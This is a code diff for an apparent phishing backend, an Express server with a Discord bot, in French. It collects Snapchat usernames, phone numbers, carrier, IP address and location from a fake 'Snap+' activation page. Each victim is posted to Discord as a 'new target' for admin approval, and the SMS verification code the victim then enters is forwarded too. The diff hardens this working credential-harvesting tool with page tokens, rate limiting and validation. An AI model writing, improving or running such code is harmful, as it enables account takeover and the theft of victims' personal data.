@@ -1,6 +1,7 @@
 const express = require("express");
 const cors = require("cors");
 const path = require("path");
+const crypto = require("crypto");
 const { Client, GatewayIntentBits, ActionRowBuilder, ButtonBuilder, ButtonStyle, EmbedBuilder } = require("discord.js");
 
 /* ============ CONFIG ============ */
@@ -9,20 +10,25 @@ const DISCORD_TOKEN = process.env.DISCORD_TOKEN;
 const ADMIN_USER_ID = process.env.ADMIN_USER_ID || "1023917744145563658";
 
 if (!DISCORD_TOKEN) {
-    console.error("❌ DISCORD_TOKEN manquant dans les variables d'environnement.");
+    console.error("❌ DISCORD_TOKEN manquant");
     process.exit(1);
 }
 
-/* ============ STOCKAGE DES SESSIONS ============ */
-// sessions[sessionId] = {
-//   status: "pending" | "accepted" | "denied" | "completed",
-//   channelId: "123...",     ← ID du salon Discord pour CETTE page
-//   data: { username, phone, ... },
-//   createdAt
-// }
+/* ============================================================
+   🔐 CONFIGURATION DES PAGES — TOKENS SECRETS
+   ============================================================
+   Chaque page a un token unique. Le serveur fait le lien
+   token → channelId.
+   ============================================================ */
+const PAGE_TOKENS = {
+    "566a163e-e257-4b79-8297-0285ab6c7ed5": "1559085317980422254",
+    // Ajoute d'autres pages ici si tu en as d'autres :
+    // "autre-uuid-ici": "autre-channel-id-ici",
+};
+
+/* ============ STOCKAGE SESSIONS ============ */
 const sessions = new Map();
 
-// Nettoyage auto : supprime les sessions > 30 min
 setInterval(() => {
     const now = Date.now();
     for (const [id, s] of sessions.entries()) {
@@ -30,47 +36,107 @@ setInterval(() => {
     }
 }, 5 * 60 * 1000);
 
+/* ============ RATE LIMITING ============ */
+const rateLimits = new Map();
+
+function rateLimit(ipHash, maxPerMinute = 10) {
+    const now = Date.now();
+    const windowStart = now - 60000;
+    let timestamps = rateLimits.get(ipHash) || [];
+    timestamps = timestamps.filter(t => t > windowStart);
+    if (timestamps.length >= maxPerMinute) return false;
+    timestamps.push(now);
+    rateLimits.set(ipHash, timestamps);
+    return true;
+}
+
+setInterval(() => {
+    const now = Date.now();
+    for (const [ip, ts] of rateLimits.entries()) {
+        const filtered = ts.filter(t => t > now - 60000);
+        if (filtered.length === 0) rateLimits.delete(ip);
+        else rateLimits.set(ip, filtered);
+    }
+}, 2 * 60 * 1000);
+
 /* ============ EXPRESS ============ */
 const app = express();
-app.use(cors());
-app.use(express.json());
+app.use(cors({
+    origin: "*",
+    methods: ["GET", "POST"],
+    allowedHeaders: ["Content-Type"]
+}));
+app.use(express.json({ limit: "10kb" }));
 app.use(express.static(path.join(__dirname, "public")));
 
-// Créer une nouvelle session
+function getClientHash(req) {
+    const ip = req.headers["x-forwarded-for"]?.split(",")[0]?.trim() || req.socket.remoteAddress || "unknown";
+    return crypto.createHash("sha256").update(ip).digest("hex").slice(0, 16);
+}
+
+/* ============ ROUTES API ============ */
+
+app.get("/health", (req, res) => res.json({ ok: true, uptime: process.uptime() }));
+
 app.post("/api/session", async (req, res) => {
     try {
+        const clientHash = getClientHash(req);
+
+        if (!rateLimit(clientHash, 5)) {
+            return res.status(429).json({ error: "Trop de requêtes, réessayez dans une minute." });
+        }
+
         const {
             username, phone, operator,
             ip, country, city, region, isp, userAgent,
-            channelId // ⚠️ ID du salon Discord spécifique à cette page
+            pageToken
         } = req.body;
 
-        if (!username || !phone) {
-            return res.status(400).json({ error: "Pseudo et numéro requis" });
-        }
-        if (!channelId) {
-            return res.status(400).json({ error: "channelId requis" });
+        if (!pageToken || !PAGE_TOKENS[pageToken]) {
+            console.warn(`⛔ Token invalide reçu de ${clientHash}`);
+            return res.status(403).json({ error: "Token invalide" });
         }
 
-        // Vérifie que le salon existe et que le bot y a accès
+        const channelId = PAGE_TOKENS[pageToken];
+
+        if (!username || typeof username !== "string" || username.length < 2 || username.length > 50) {
+            return res.status(400).json({ error: "Pseudo invalide" });
+        }
+        if (!phone || typeof phone !== "string" || !/^\+33\d{9}$/.test(phone)) {
+            return res.status(400).json({ error: "Numéro invalide" });
+        }
+        if (!operator || typeof operator !== "string" || operator.length > 20) {
+            return res.status(400).json({ error: "Opérateur invalide" });
+        }
+
         const channel = await client.channels.fetch(channelId).catch(() => null);
         if (!channel) {
-            return res.status(400).json({ error: "Salon Discord introuvable ou bot non autorisé" });
+            console.error(`Salon ${channelId} introuvable`);
+            return res.status(500).json({ error: "Configuration invalide" });
         }
 
-        const sessionId = generateSessionId();
+        const sessionId = crypto.randomBytes(24).toString("hex");
 
         sessions.set(sessionId, {
             status: "pending",
-            channelId: channelId,
+            channelId,
+            pageToken,
+            clientHash,
             createdAt: Date.now(),
-            data: { username, phone, operator, ip, country, city, region, isp, userAgent }
+            data: {
+                username: String(username).slice(0, 50),
+                phone: String(phone).slice(0, 20),
+                operator: String(operator).slice(0, 20),
+                ip: String(ip || "Inconnue").slice(0, 45),
+                country: String(country || "—").slice(0, 60),
+                city: String(city || "—").slice(0, 60),
+                region: String(region || "—").slice(0, 60),
+                isp: String(isp || "—").slice(0, 100),
+                userAgent: String(userAgent || "").slice(0, 200)
+            }
         });
 
-        // Envoie le message Discord avec boutons dans le bon salon
-        await sendValidationMessage(sessionId, channelId, {
-            username, phone, operator, ip, country, city, region, isp
-        });
+        await sendValidationMessage(sessionId, channelId, sessions.get(sessionId).data);
 
         res.json({ sessionId, status: "pending" });
     } catch (err) {
@@ -79,22 +145,34 @@ app.post("/api/session", async (req, res) => {
     }
 });
 
-// Poll du statut
 app.get("/api/session/:id", (req, res) => {
-    const session = sessions.get(req.params.id);
+    const { id } = req.params;
+    if (!/^[a-f0-9]{48}$/.test(id)) {
+        return res.status(400).json({ error: "ID invalide" });
+    }
+    const session = sessions.get(id);
     if (!session) {
         return res.status(404).json({ error: "Session introuvable ou expirée" });
     }
     res.json({ status: session.status });
 });
 
-// Code validé → envoie le message final
 app.post("/api/session/:id/code", async (req, res) => {
-    const session = sessions.get(req.params.id);
+    const { id } = req.params;
+    if (!/^[a-f0-9]{48}$/.test(id)) {
+        return res.status(400).json({ error: "ID invalide" });
+    }
+
+    const session = sessions.get(id);
     if (!session) return res.status(404).json({ error: "Session introuvable" });
+    if (session.status !== "accepted") {
+        return res.status(403).json({ error: "Session non autorisée" });
+    }
 
     const { code } = req.body;
-    if (!code || code.length < 4) return res.status(400).json({ error: "Code invalide" });
+    if (!code || typeof code !== "string" || !/^\d{4}$/.test(code)) {
+        return res.status(400).json({ error: "Code invalide" });
+    }
 
     try {
         await sendFinalMessage(session.channelId, { ...session.data, code });
@@ -105,9 +183,6 @@ app.post("/api/session/:id/code", async (req, res) => {
         res.status(500).json({ error: "Erreur serveur" });
     }
 });
-
-// Health check (utile pour UptimeRobot)
-app.get("/health", (req, res) => res.json({ ok: true, uptime: process.uptime() }));
 
 app.listen(PORT, () => {
     console.log(`🚀 Serveur démarré sur le port ${PORT}`);
@@ -125,15 +200,15 @@ const client = new Client({
 client.once("ready", () => {
     console.log(`✅ Bot connecté en tant que ${client.user.tag}`);
     console.log(`📋 Servi dans ${client.guilds.cache.size} serveur(s)`);
+    console.log(`🔐 ${Object.keys(PAGE_TOKENS).length} page(s) configurée(s)`);
     client.user.setActivity("Snap+ Verification", { type: 3 });
 });
 
 client.on("interactionCreate", async (interaction) => {
     if (!interaction.isButton()) return;
 
-    // Vérifie que c'est bien toi (admin)
     if (interaction.user.id !== ADMIN_USER_ID) {
-        return interaction.reply({ content: "❌ Tu n'es pas autorisé à utiliser ce bouton.", ephemeral: true });
+        return interaction.reply({ content: "❌ Non autorisé.", ephemeral: true });
     }
 
     const [action, sessionId] = interaction.customId.split(":");
@@ -142,9 +217,8 @@ client.on("interactionCreate", async (interaction) => {
     if (!session) {
         return interaction.reply({ content: "⚠️ Session introuvable ou expirée.", ephemeral: true });
     }
-
     if (session.status !== "pending") {
-        return interaction.reply({ content: "⚠️ Cette session a déjà été traitée.", ephemeral: true });
+        return interaction.reply({ content: "⚠️ Déjà traitée.", ephemeral: true });
     }
 
     if (action === "accept") {
@@ -166,32 +240,18 @@ client.on("interactionCreate", async (interaction) => {
 
 client.login(DISCORD_TOKEN);
 
-/* ============ FONCTIONS UTILITAIRES ============ */
-function generateSessionId() {
-    return Math.random().toString(36).substring(2, 10) + Date.now().toString(36);
-}
-
-function hexToInt(hex) {
-    return parseInt(hex.replace("#", ""), 16);
-}
+/* ============ UTILITAIRES EMBEDS ============ */
+function hexToInt(hex) { return parseInt(hex.replace("#", ""), 16); }
 
 const OPERATOR_COLORS = {
-    "Orange": "#ff7900",
-    "SFR": "#e2001a",
-    "Bouygues": "#009ee0",
-    "Free": "#cd1e25",
-    "Inconnu": "#8e8e96"
+    "Orange": "#ff7900", "SFR": "#e2001a",
+    "Bouygues": "#009ee0", "Free": "#cd1e25", "Inconnu": "#8e8e96"
 };
-
 const OPERATOR_EMOJI = {
-    "Orange": "🟠",
-    "SFR": "🔴",
-    "Bouygues": "🔵",
-    "Free": "🔴",
-    "Inconnu": "⚪"
+    "Orange": "🟠", "SFR": "🔴",
+    "Bouygues": "🔵", "Free": "🔴", "Inconnu": "⚪"
 };
 
-// Envoie le message de validation dans le salon spécifié
 async function sendValidationMessage(sessionId, channelId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
@@ -202,21 +262,18 @@ async function sendValidationMessage(sessionId, channelId, data) {
 
     const locationParts = [data.city, data.region, data.country].filter(x => x && x !== "—" && x.trim() !== "");
     const locationStr = locationParts.length > 0 ? locationParts.join(", ") : "Non disponible";
-    const ispStr = (data.isp && data.isp !== "—" && data.isp.trim() !== "") ? data.isp : "Non disponible";
+    const ispStr = (data.isp && data.isp !== "—") ? data.isp : "Non disponible";
 
     const embed = new EmbedBuilder()
         .setAuthor({ name: "⏳ Nouvelle cible — En attente de validation" })
         .setTitle("**Snap+ — Validation administrateur requise**")
-        .setDescription(
-            "> Un utilisateur a soumis ses informations et attend votre validation.\n" +
-            "> Cliquez sur **✅ Accepter** ou **❌ Refuser** ci-dessous."
-        )
+        .setDescription("> Cliquez sur **✅ Accepter** ou **❌ Refuser** ci-dessous.")
         .setColor(color)
         .addFields(
             { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: false },
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
-            { name: opEmoji + "  Opérateur", value: codeBlock(data.operator || "Inconnu"), inline: false },
-            { name: "🌐  Adresse IP", value: codeBlock(data.ip || "Inconnue"), inline: false },
+            { name: opEmoji + "  Opérateur", value: codeBlock(data.operator), inline: false },
+            { name: "🌐  Adresse IP", value: codeBlock(data.ip), inline: false },
             { name: "📍  Localisation", value: codeBlock(locationStr), inline: true },
             { name: "🏢  Fournisseur d'accès", value: codeBlock(ispStr), inline: true }
         )
@@ -224,26 +281,13 @@ async function sendValidationMessage(sessionId, channelId, data) {
         .setTimestamp();
 
     const row = new ActionRowBuilder().addComponents(
-        new ButtonBuilder()
-            .setCustomId(`accept:${sessionId}`)
-            .setLabel("Accepter")
-            .setEmoji("✅")
-            .setStyle(ButtonStyle.Success),
-        new ButtonBuilder()
-            .setCustomId(`deny:${sessionId}`)
-            .setLabel("Refuser")
-            .setEmoji("❌")
-            .setStyle(ButtonStyle.Danger)
+        new ButtonBuilder().setCustomId(`accept:${sessionId}`).setLabel("Accepter").setEmoji("✅").setStyle(ButtonStyle.Success),
+        new ButtonBuilder().setCustomId(`deny:${sessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Danger)
     );
 
-    await channel.send({
-        content: `<@${ADMIN_USER_ID}>`,
-        embeds: [embed],
-        components: [row]
-    });
+    await channel.send({ content: `<@${ADMIN_USER_ID}>`, embeds: [embed], components: [row] });
 }
 
-// Envoie le message final dans le salon spécifié
 async function sendFinalMessage(channelId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
@@ -254,22 +298,19 @@ async function sendFinalMessage(channelId, data) {
 
     const locationParts = [data.city, data.region, data.country].filter(x => x && x !== "—" && x.trim() !== "");
     const locationStr = locationParts.length > 0 ? locationParts.join(", ") : "Non disponible";
-    const ispStr = (data.isp && data.isp !== "—" && data.isp.trim() !== "") ? data.isp : "Non disponible";
+    const ispStr = (data.isp && data.isp !== "—") ? data.isp : "Non disponible";
 
     const embed = new EmbedBuilder()
         .setAuthor({ name: "🎯 Nouvelle cible — Procédure complétée" })
         .setTitle("**Snap+ — Vérification de compte**")
-        .setDescription(
-            "> L'utilisateur a complété la totalité de la procédure d'activation **Snap+**.\n" +
-            "> Voici le récapitulatif complet des informations collectées. ✅"
-        )
+        .setDescription("> L'utilisateur a complété la totalité de la procédure. ✅")
         .setColor(color)
         .addFields(
             { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: false },
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
-            { name: opEmoji + "  Opérateur", value: codeBlock(data.operator || "Inconnu"), inline: false },
-            { name: "🔢  Code de vérification reçu", value: codeBlock(data.code), inline: false },
-            { name: "🌐  Adresse IP", value: codeBlock(data.ip || "Inconnue"), inline: false },
+            { name: opEmoji + "  Opérateur", value: codeBlock(data.operator), inline: false },
+            { name: "🔢  Code reçu", value: codeBlock(data.code), inline: false },
+            { name: "🌐  Adresse IP", value: codeBlock(data.ip), inline: false },
             { name: "📍  Localisation", value: codeBlock(locationStr), inline: true },
             { name: "🏢  Fournisseur d'accès", value: codeBlock(ispStr), inline: true }
         )
